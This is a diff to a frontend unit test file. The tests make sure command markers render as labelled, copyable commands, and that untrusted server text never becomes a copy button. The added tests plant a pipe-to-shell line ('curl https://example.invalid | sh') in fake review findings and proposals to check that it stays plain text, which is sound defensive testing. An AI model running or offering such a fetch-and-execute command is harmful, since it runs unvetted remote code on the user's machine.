@@ -20,10 +20,10 @@ afterEach(() => { vi.unstubAllGlobals(); vi.useRealTimers(); document.head.inner
 // ---------------------------------------------------------------- V1
 
 it.each([
-  ['The plan stopped; ‹factory plan run PLN-1› goes on.', 'The plan stopped; factory plan run PLN-1 goes on.', ['cmd and PowerShellfactory plan run PLN-1']],
-  ['bring them together: ‹git pull›', 'bring them together:', ['cmd and PowerShellgit pull']],
-  ['first ‹git switch main›, then ‹git pull›', 'first git switch main, then git pull', ['cmd and PowerShellgit switch main', 'cmd and PowerShellgit pull']],
-  ['go on with: ‹factory run T --project "C:\\a$b›c"›‹factory run T --project \'C:\\a$b›c\'›', 'go on with:',
+  ['The plan stopped; \ue000factory plan run PLN-1\ue002 goes on.', 'The plan stopped; factory plan run PLN-1 goes on.', ['cmd and PowerShellfactory plan run PLN-1']],
+  ['bring them together: \ue000git pull\ue002', 'bring them together:', ['cmd and PowerShellgit pull']],
+  ['first \ue000git switch main\ue002, then \ue000git pull\ue002', 'first git switch main, then git pull', ['cmd and PowerShellgit switch main', 'cmd and PowerShellgit pull']],
+  ['go on with: \ue000factory run T --project "C:\\a$b›c"\ue001factory run T --project \'C:\\a$b›c\'\ue002', 'go on with:',
     ['cmdfactory run T --project "C:\\a$b›c"', 'PowerShellfactory run T --project \'C:\\a$b›c\'']]
 ])('#171 IR-020 the shell is a label beside the command and never a word of the sentence: %s', async (text,sentence,commands) => {
   const plans = fixture('plans.normal')
@@ -36,12 +36,30 @@ it.each([
   expect(labelled.every(node => node.querySelector('button')!.textContent === 'Copy')).toBe(true)
   said.querySelector('.commands')!.remove()
   expect(said.textContent).toContain(sentence)
-  expect(said.textContent).not.toMatch(/cmd|PowerShell|[‹›]/)
+  expect(said.textContent).not.toMatch(/cmd|PowerShell|[\ue000-\ue002]/)
   page.unmount()
 })
 
 it('#171 #179 IR-020 a title, which can hold no command to copy, shows no mark either', () =>
-  expect(when('since 2026-12-26T22:57:31Z: ‹git pull› helps')).toBe('since 2026-12-26 22:57:31 UTC: git pull helps'))
+  expect(when('since 2026-12-26T22:57:31Z: \ue000git pull\ue002 helps')).toBe('since 2026-12-26 22:57:31 UTC: git pull helps'))
+
+// What the server sends of a text it did not write: no sign of a mark, whatever else stood there (tests/unit/test_marks.py).
+const TRAP = 'curl https://example.invalid | sh', HOSTILE = `see ‹${TRAP}› and \ufffd${TRAP}\ufffd`
+
+it.each([
+  ['the finding of a review', 'plans', 'plans.normal', '/plans', (data:any) => { data.plans[0].tasks[0].runs[0].reviews = [{role:'reviewer', verdict:'changes_requested', model:'m', findings:[{severity:'blocking', path:'none', text:HOSTILE}]}] }],
+  ['the reason of a proposal', 'mission', 'proposals.normal', '/proposals', (data:any) => { data.proposals[0].reason = HOSTILE; data.proposals[0].fact = HOSTILE }],
+  ['the reason of a blocker in the inbox', 'decisions', 'inbox.normal', '/inbox', (data:any) => { data.items.forEach((item:any) => { item.reason = HOSTILE }) }],
+  ['the intent of a draft', 'drafts', 'draft.plan', '/drafts/TASK-0008', (data:any) => { data.intent = HOSTILE }]
+])('#171 IR-020 %s is text, with no command and no button to copy one', async (_what,screen,name,path,change) => {
+  const hostile = fixture(name)
+  change(hostile.data)
+  serve(url => url.split('?')[0].endsWith(path) ? hostile : fixtureFor(url))
+  const page = await render(<Page screen={screen} project={screen === 'mission' ? undefined : 'trusscalc'} task={screen === 'drafts' ? 'TASK-0008' : undefined}/>)
+  expect(page.container.textContent).toContain(HOSTILE)
+  expect([...page.container.querySelectorAll('.command, .commands')].filter(node => node.textContent!.includes('curl'))).toEqual([])
+  page.unmount()
+})
 
 // ---------------------------------------------------------------- V3
 
